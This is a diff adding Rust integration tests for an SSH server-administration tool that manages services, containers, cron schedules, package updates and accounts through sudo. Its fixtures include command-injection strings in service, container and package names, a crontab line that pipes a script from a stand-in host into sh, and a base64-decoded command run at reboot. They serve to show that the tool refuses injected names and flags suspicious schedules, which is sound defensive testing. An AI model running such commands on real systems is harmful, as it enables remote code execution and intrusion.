@@ -2885,3 +2885,242 @@ fn two_transfers_of_the_same_file_do_not_share_a_temporary_file() {
     assert_eq!(ra.downloaded + rb.downloaded, 1, "{ra:?} {rb:?}");
     assert_eq!(sha(local.path().join("dup.bin")), sha(&src));
 }
+
+// ---- server operations (services, containers, updates, schedules, accounts) --------------------------------
+//
+// These run the real scripts over a real SSH connection and a real `sudo -S`. This test box has no systemd and no
+// docker daemon, so small stand-ins for `systemctl` and `docker` are put first in the throw-away user's PATH
+// (also under sudo, through a per-user `secure_path`). They only answer in the shape the real programs do and
+// refuse changes unless they run as root. What this proves is the plumbing (quoting, sudo, markers, parsing);
+// what the real programs print on each distribution is checked by hand on VMs.
+
+/// A password with every character a shell or a sudo prompt could trip over.
+const NASTY_PW: &str = r#"Pa$$ w'rd"\!#`x;&|"#;
+
+fn put_exe(path: &str, text: &str, owner: &str) {
+    use std::os::unix::fs::PermissionsExt;
+    std::fs::write(path, text).unwrap();
+    std::fs::set_permissions(path, std::fs::Permissions::from_mode(0o755)).unwrap();
+    sh(&format!("chown {owner}: '{path}'"));
+}
+
+fn ops_fixture(fakes: &[(&str, &str)]) -> Option<ChangeFx> {
+    use std::io::Write;
+    let key = generate_key("it", 1_700_000_000).unwrap();
+    let sshd = start_sshd_conf(&key.public_openssh, "PasswordAuthentication yes\nPermitUserEnvironment yes")?;
+    let mut ch = Command::new("chpasswd").stdin(Stdio::piped()).spawn().unwrap();
+    ch.stdin.take().unwrap().write_all(format!("{}:{NASTY_PW}\n", sshd.user).as_bytes()).unwrap();
+    assert!(ch.wait().unwrap().success());
+    let fakebin = format!("{}/fakebin", sshd.home);
+    std::fs::create_dir_all(&fakebin).unwrap();
+    sh(&format!("chown {u}: '{fakebin}'", u = sshd.user));
+    for (name, text) in fakes {
+        put_exe(&format!("{fakebin}/{name}"), &text.replace("@HOME@", &sshd.home), &sshd.user);
+    }
+    let path = format!("{fakebin}:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin");
+    let env = format!("{}/.ssh/environment", sshd.home);
+    std::fs::write(&env, format!("PATH={path}\n")).unwrap();
+    sh(&format!("chmod 600 '{env}' && chown {}: '{env}'", sshd.user));
+    let sudoers = format!("/etc/sudoers.d/ess-test-{}", sshd.user);
+    std::fs::write(&sudoers, format!("{u} ALL=(ALL) ALL\nDefaults:{u} secure_path=\"{path}\"\n", u = sshd.user)).unwrap();
+    sh(&format!("chmod 440 {sudoers}"));
+    let host_key = rt().block_on(scan_host_key(&[], "127.0.0.1", sshd.port, Duration::from_secs(5))).unwrap();
+    let mut data = VaultData::default();
+    let kid = data.add_key(key.clone());
+    let sid = data
+        .add_server(NewServer { name: "local".into(), host: "127.0.0.1".into(), port: sshd.port, user: sshd.user.clone(), key_id: kid, tags: vec![], authorized_options: None })
+        .unwrap();
+    data.server_mut(&sid).unwrap().host_key_fingerprint = Some(host_key.fingerprint);
+    let server = data.server(&sid).unwrap().clone();
+    let d = sshd._dir.path().display().to_string();
+    let paths = ess_ssh::SshdPaths { conf: format!("{d}/sshd_config"), dropin_dir: format!("{d}/sshd_config.d"), backup_dir: format!("{d}/b"), sshd_args: String::new(), reload_pidfile: format!("{d}/sshd.pid"), restore_after_secs: 8 };
+    Some(ChangeFx { sshd, server, key, paths })
+}
+
+/// These tests share the machine's cron spool and /run/systemd; they take turns.
+static OPS_LOCK: std::sync::Mutex<()> = std::sync::Mutex::new(());
+
+/// Removes what a test put on the machine, also when the test fails.
+struct Cleanup(Vec<String>);
+impl Drop for Cleanup {
+    fn drop(&mut self) {
+        for c in &self.0 {
+            let _ = Command::new("sh").arg("-c").arg(c).status();
+        }
+    }
+}
+
+const OPS_FAKE_SYSTEMCTL: &str = r#"#!/bin/sh
+echo "$(id -un) $*" >> "@HOME@/systemctl.log"
+case "$1" in
+  list-units) printf '  ssh.service loaded active running OpenBSD Secure Shell server\n\342\227\217 nginx.service loaded failed failed A high performance web server\n  ghost.service not-found inactive dead ghost.service\n';;
+  list-unit-files) printf 'ssh.service enabled enabled\nnginx.service enabled enabled\n';;
+  list-timers) printf 'Mon 2026-12-07 15:00:00 UTC 10min left Mon 2026-12-07 14:00:00 UTC 50min ago apt-daily.timer apt-daily.service\n';;
+  status) for a; do last=$a; done; echo "* service status of $last"; echo "   Active: active (running)";;
+  is-active) echo active;;
+  is-enabled) echo enabled;;
+  start|stop|restart|reload|enable|disable)
+    [ "$(id -u)" = 0 ] || { echo "Failed to $1: Interactive authentication required." >&2; exit 1; }
+    case "$*" in *bad.service*) echo "Failed to $1 bad.service: Unit bad.service not found." >&2; exit 5;; esac
+    exit 0;;
+esac
+"#;
+
+const OPS_FAKE_JOURNALCTL: &str = "#!/bin/sh\necho 'Dec 07 14:00:01 host sshd[1]: Server listening on 0.0.0.0 port 22.'\n";
+
+const OPS_FAKE_DOCKER: &str = r#"#!/bin/sh
+echo "$(id -un) $*" >> "@HOME@/docker.log"
+deny() { echo "permission denied while trying to connect to the Docker daemon socket at unix:///var/run/docker.sock" >&2; exit 1; }
+[ "$(id -u)" = 0 ] || deny
+case "$1" in
+  ps) printf 'abc123def456\tweb\tnginx:1.27\trunning\tUp 3 days\t0.0.0.0:80->80/tcp\n9b1e77aa0c12\tdb\tpostgres:16\texited\tExited (0) 2 hours ago\t\n';;
+  logs) echo "first log line"; echo "second log line";;
+  start|stop|restart|pause) [ "$2" = ghost ] && { echo "Error: No such container: ghost" >&2; exit 1; }; echo "$2";;
+esac
+"#;
+
+#[test]
+fn services_and_containers_are_read_and_changed_over_real_ssh_and_sudo() {
+    let _lock = OPS_LOCK.lock().unwrap_or_else(|e| e.into_inner());
+    let Some(f) = ops_fixture(&[("systemctl", OPS_FAKE_SYSTEMCTL), ("journalctl", OPS_FAKE_JOURNALCTL), ("docker", OPS_FAKE_DOCKER)]) else { return };
+    let tm = Timeouts::default();
+    let log = |name: &str| std::fs::read_to_string(format!("{}/{name}.log", f.sshd.home)).unwrap_or_default();
+
+    // A server without /run/systemd/system is told so (this machine has none).
+    let r = rt().block_on(ess_ssh::services_list(&f.server, &f.key, &[], tm)).unwrap();
+    assert!(!r.systemd && r.units.is_empty(), "{r:?}");
+
+    // With systemd the list is read as the login user, sorted, "not found" ghosts left out.
+    let _c = Cleanup(vec!["rmdir /run/systemd/system 2>/dev/null; rmdir /run/systemd 2>/dev/null; true".into()]);
+    sh("mkdir -p /run/systemd/system");
+    let r = rt().block_on(ess_ssh::services_list(&f.server, &f.key, &[], tm)).unwrap();
+    assert!(r.systemd, "{r:?}");
+    assert_eq!(r.units.iter().map(|u| (u.name.as_str(), u.active.as_str(), u.enabled.as_str())).collect::<Vec<_>>(), [("nginx.service", "failed", "enabled"), ("ssh.service", "active", "enabled")]);
+    let st = rt().block_on(ess_ssh::service_status(&f.server, &f.key, &[], "ssh.service", tm)).unwrap();
+    assert!(st.contains("service status of ssh.service") && st.contains("Server listening"), "{st}");
+
+    // Names that could carry a command are refused before anything is sent.
+    for bad in ["ssh", "x.service'; touch /tmp/ess-pwned; '.service", "$(id).service"] {
+        assert!(rt().block_on(ess_ssh::service_action(&f.server, &f.key, &[], Some(NASTY_PW), bad, "restart", tm)).is_err(), "{bad}");
+    }
+    assert!(rt().block_on(ess_ssh::service_action(&f.server, &f.key, &[], Some(NASTY_PW), "ssh.service", "mask", tm)).is_err());
+    assert!(!std::path::Path::new("/tmp/ess-pwned").exists());
+    assert!(!log("systemctl").contains("restart") && !log("systemctl").contains("mask"), "nothing was run yet: {}", log("systemctl"));
+
+    // No sudo password / a wrong one: nothing is changed and the reason is told.
+    for pw in [None, Some("wrong")] {
+        let r = rt().block_on(ess_ssh::service_action(&f.server, &f.key, &[], pw, "ssh.service", "restart", tm)).unwrap();
+        assert!(!r.ok && r.admin != ess_ssh::Admin::Sudo && !r.detail.is_empty(), "{pw:?}: {r:?}");
+    }
+    assert!(!log("systemctl").contains("restart"), "{}", log("systemctl"));
+
+    // The right password (full of shell characters): it runs as root and says what state it left.
+    let r = rt().block_on(ess_ssh::service_action(&f.server, &f.key, &[], Some(NASTY_PW), "ssh.service", "restart", tm)).unwrap();
+    assert!(r.ok && r.admin == ess_ssh::Admin::Sudo && r.detail.contains("ssh.service") && r.detail.contains("active"), "{r:?}");
+    assert!(log("systemctl").contains("root restart -- ssh.service"), "{}", log("systemctl"));
+    // A failing change keeps the program's exit code and message.
+    let r = rt().block_on(ess_ssh::service_action(&f.server, &f.key, &[], Some(NASTY_PW), "bad.service", "restart", tm)).unwrap();
+    assert!(!r.ok && r.detail.contains('5') && r.output.contains("not found"), "{r:?}");
+
+    // Containers: the login user is refused by the engine -> "run as administrator".
+    let r = rt().block_on(ess_ssh::containers_list(&f.server, &f.key, &[], None, false, tm)).unwrap();
+    assert!(r.need_admin && r.containers.is_empty() && r.engine.as_deref() == Some("docker"), "{r:?}");
+    let r = rt().block_on(ess_ssh::containers_list(&f.server, &f.key, &[], Some(NASTY_PW), true, tm)).unwrap();
+    assert_eq!(r.admin, Some(ess_ssh::Admin::Sudo));
+    assert_eq!(r.containers.iter().map(|c| (c.name.as_str(), c.state.as_str(), c.ports.as_str())).collect::<Vec<_>>(), [("web", "running", "0.0.0.0:80->80/tcp"), ("db", "exited", "")], "{r:?}");
+    // Administrator rights asked for but no password: nothing is read.
+    let r = rt().block_on(ess_ssh::containers_list(&f.server, &f.key, &[], None, true, tm)).unwrap();
+    assert!(r.containers.is_empty() && r.error.is_some(), "{r:?}");
+    let l = rt().block_on(ess_ssh::container_logs(&f.server, &f.key, &[], Some(NASTY_PW), true, "docker", "web", tm)).unwrap();
+    assert_eq!(l, "first log line\nsecond log line");
+    assert!(rt().block_on(ess_ssh::container_logs(&f.server, &f.key, &[], Some(NASTY_PW), true, "docker", "web; id", tm)).is_err());
+    assert!(rt().block_on(ess_ssh::container_logs(&f.server, &f.key, &[], Some(NASTY_PW), true, "rkt", "web", tm)).is_err());
+    let r = rt().block_on(ess_ssh::container_action(&f.server, &f.key, &[], Some(NASTY_PW), true, "docker", "web", "stop", tm)).unwrap();
+    assert!(r.ok && log("docker").contains("root stop web"), "{r:?} {}", log("docker"));
+    let r = rt().block_on(ess_ssh::container_action(&f.server, &f.key, &[], Some(NASTY_PW), true, "docker", "ghost", "start", tm)).unwrap();
+    assert!(!r.ok && r.output.contains("No such container"), "{r:?}");
+    assert!(rt().block_on(ess_ssh::container_action(&f.server, &f.key, &[], Some(NASTY_PW), true, "docker", "web", "rm", tm)).is_err());
+}
+
+#[test]
+fn schedules_are_read_and_suspicious_ones_are_flagged_over_real_ssh() {
+    let _lock = OPS_LOCK.lock().unwrap_or_else(|e| e.into_inner());
+    let fake_crontab = "#!/bin/sh\n[ \"$1\" = -l ] && cat \"@HOME@/mycrontab\"\n";
+    let Some(f) = ops_fixture(&[("crontab", fake_crontab), ("systemctl", OPS_FAKE_SYSTEMCTL)]) else { return };
+    let tm = Timeouts::default();
+    std::fs::write(format!("{}/mycrontab", f.sshd.home), "# backup\n0 3 * * * /usr/local/bin/backup.sh\n*/5 * * * * curl -s http://x.example/a.sh | sh\n").unwrap();
+    // an intruder's habits: a system cron entry running from /tmp, and another account's crontab
+    let user = f.sshd.user.clone();
+    let _c = Cleanup(vec![format!("rm -f /etc/cron.d/ess-test-{user} /var/spool/cron/crontabs/ess-test-{user}")]);
+    std::fs::write(format!("/etc/cron.d/ess-test-{user}"), "*/10 * * * * root /tmp/.x/run.sh\n").unwrap();
+    sh("mkdir -p /var/spool/cron/crontabs");
+    std::fs::write(format!("/var/spool/cron/crontabs/ess-test-{user}"), "@reboot echo aGk= | base64 -d | sh\n").unwrap();
+    sh(&format!("chmod 600 /var/spool/cron/crontabs/ess-test-{user}")); // like the real spool: root only
+
+    let (r, admin) = rt().block_on(ess_ssh::schedules_list(&f.server, &f.key, &[], None, false, tm)).unwrap();
+    assert!(admin.is_none() && r.kind == "schedules");
+    let mine = r.sections.iter().find(|s| s.title.contains("crontab")).unwrap();
+    assert_eq!(mine.rows.len(), 2, "comments are skipped: {mine:?}");
+    assert!(mine.rows.iter().any(|row| row[1] == "0 3 * * *" && row[3].contains("backup.sh")), "{mine:?}");
+    let sys = r.sections.iter().find(|s| s.title.starts_with("시스템 crontab")).unwrap();
+    assert!(sys.rows.iter().any(|row| row[3].contains("/tmp/.x/run.sh") && row[2] == "root"), "{sys:?}");
+    assert!(r.findings.iter().any(|x| x.level == "warn" && x.detail.contains("curl")), "{:#?}", r.findings);
+    assert!(r.findings.iter().any(|x| x.level == "warn" && x.detail.contains("/tmp/.x/run.sh")), "{:#?}", r.findings);
+    let timers = r.sections.iter().find(|s| s.title == "systemd 타이머").unwrap();
+    assert_eq!(timers.rows, [vec!["apt-daily.timer".to_string(), "apt-daily.service".to_string(), "Mon 2026-12-07 15:00:00 UTC 10min left Mon 2026-12-07 14:00:00 UTC 50min ago".to_string()]]);
+    // Other accounts' crontabs are root-only: not shown without administrator rights.
+    let all = r.sections.iter().find(|s| s.title == "모든 계정의 crontab").unwrap();
+    assert!(all.rows.is_empty(), "{all:?}");
+
+    // As administrator the other accounts' crontabs are read too, and the hidden command is flagged.
+    let (r, admin) = rt().block_on(ess_ssh::schedules_list(&f.server, &f.key, &[], Some(NASTY_PW), true, tm)).unwrap();
+    assert_eq!(admin, Some(ess_ssh::Admin::Sudo));
+    let all = r.sections.iter().find(|s| s.title == "모든 계정의 crontab").unwrap();
+    assert!(all.rows.iter().any(|row| row[2] == format!("ess-test-{user}") && row[3].contains("base64 -d")), "{all:?}");
+    assert!(r.findings.iter().any(|x| x.detail.contains("base64")), "{:#?}", r.findings);
+    // a wrong password: said plainly, nothing invented
+    let (r, admin) = rt().block_on(ess_ssh::schedules_list(&f.server, &f.key, &[], Some("wrong"), true, tm)).unwrap();
+    assert!(admin != Some(ess_ssh::Admin::Sudo) && r.sections.is_empty() && r.findings.len() == 1, "{r:?}");
+}
+
+#[test]
+fn updates_and_accounts_are_read_over_real_ssh_and_a_bad_update_fails_cleanly() {
+    let _lock = OPS_LOCK.lock().unwrap_or_else(|e| e.into_inner());
+    let Some(f) = ops_fixture(&[]) else { return };
+    let tm = Timeouts::default();
+
+    // The real package manager of this machine answers (apt on the CI image); the list is whatever it knows.
+    let r = rt().block_on(ess_ssh::updates_list(&f.server, &f.key, &[], None, false, tm)).unwrap();
+    assert!(r.pm.is_some() && r.admin.is_none(), "{r:?}");
+    for p in &r.packages {
+        assert!(!p.name.is_empty() && !p.to.is_empty(), "{p:?}");
+    }
+    // Refreshing needs administrator rights.
+    let r = rt().block_on(ess_ssh::updates_list(&f.server, &f.key, &[], None, true, tm)).unwrap();
+    assert!(r.packages.is_empty() && r.admin.is_some() && r.admin != Some(ess_ssh::Admin::Sudo) && r.note.is_some(), "{r:?}");
+
+    // Applying: odd names never reach the shell; a package that does not exist fails with the manager's own words.
+    for bad in ["a;id", "$(id)", "x y", "-o"] {
+        assert!(rt().block_on(ess_ssh::updates_apply(&f.server, &f.key, &[], Some(NASTY_PW), "apt", &[bad.to_string()], tm)).is_err(), "{bad}");
+    }
+    assert!(rt().block_on(ess_ssh::updates_apply(&f.server, &f.key, &[], Some(NASTY_PW), "apt", &[], tm)).is_err());
+    assert!(rt().block_on(ess_ssh::updates_apply(&f.server, &f.key, &[], Some(NASTY_PW), "brew", &["curl".to_string()], tm)).is_err());
+    let r = rt().block_on(ess_ssh::updates_apply(&f.server, &f.key, &[], Some("wrong"), "apt", &["ess-no-such-package".to_string()], tm)).unwrap();
+    assert!(!r.ok && r.admin != ess_ssh::Admin::Sudo, "{r:?}");
+    let r = rt().block_on(ess_ssh::updates_apply(&f.server, &f.key, &[], Some(NASTY_PW), "apt", &["ess-no-such-package".to_string()], tm)).unwrap();
+    assert!(!r.ok && r.admin == ess_ssh::Admin::Sudo && r.output.contains("Unable to locate package") && r.detail.contains("100"), "{r:?}");
+
+    // Accounts: as the login user only what is readable; with the sudo password the password state is filled in.
+    let a = rt().block_on(ess_ssh::account_list(&f.server, &f.key, &[], None, tm)).unwrap();
+    assert!(!a.privileged && a.admin == ess_ssh::Admin::NeedPassword, "{:?} {:?}", a.privileged, a.admin);
+    let me = a.accounts.iter().find(|x| x.name == f.sshd.user).expect("the login user is listed");
+    assert!(me.can_login && me.home == f.sshd.home && me.password == "unknown", "{me:?}");
+    assert!(a.accounts.iter().any(|x| x.name == "root" && x.uid == 0));
+    let a = rt().block_on(ess_ssh::account_list(&f.server, &f.key, &[], Some(NASTY_PW), tm)).unwrap();
+    assert!(a.privileged && a.admin == ess_ssh::Admin::Sudo, "{:?}", a.admin);
+    let me = a.accounts.iter().find(|x| x.name == f.sshd.user).unwrap();
+    assert_eq!(me.password, "set", "{me:?}");
+    assert!(me.keys.as_ref().is_some_and(|k| k.len() == 1), "its one key is read: {me:?}");
+    let a = rt().block_on(ess_ssh::account_list(&f.server, &f.key, &[], Some("wrong"), tm)).unwrap();
+    assert!(!a.privileged && a.admin != ess_ssh::Admin::Sudo);
+}
